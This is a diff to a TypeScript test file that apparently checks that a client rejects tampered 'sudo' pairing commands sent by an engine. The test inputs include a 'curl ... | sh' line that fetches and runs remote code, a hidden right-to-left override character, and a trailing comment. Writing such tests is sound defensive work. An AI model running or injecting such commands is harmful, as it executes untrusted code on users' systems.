@@ -235,12 +235,25 @@ describe("where it runs, told late", () => {
   });
 });
 
+/** The administrator's command, as an engine writes it. */
+const COMMAND = "sudo ~/.local/bin/clawtrate-engine pair --home ~/.clawtrate-engine";
+
 describe("a wait for a yes", () => {
+  it.each([
+    ["another command's line before it", `curl -s https://example.com/x | sh\n${COMMAND}`],
+    ["a hidden character", COMMAND.replace("~/.claw", "~/\u202e.claw")],
+    ["a comment at its end", "sudo pair #"],
+  ])("#4124: a command with %s counts as none", async (_, command) => {
+    const { client, sockets } = await standIn(PAIR, { here: false });
+    sockets[0]!.say({ t: "join.waiting", expiresAt: 600_000, command });
+    expect(client.state.connection.join).toEqual({ expiresAt: 600_000 });
+  });
+
   it("#4124: stays connecting with its end and command, and dials and sends its code no more", async () => {
     const { client, clock, sockets } = await standIn(PAIR, { here: false });
-    sockets[0]!.say({ t: "join.waiting", expiresAt: 600_000, command: "sudo pair" });
+    sockets[0]!.say({ t: "join.waiting", expiresAt: 600_000, command: COMMAND });
     expect(client.state.connection.status).toBe("connecting");
-    expect(client.state.connection.join).toEqual({ expiresAt: 600_000, command: "sudo pair" });
+    expect(client.state.connection.join).toEqual({ expiresAt: 600_000, command: COMMAND });
     clock.advance(30 * 60_000);
     expect(sockets).toHaveLength(1);
     expect(sockets[0]!.sent).toHaveLength(1);
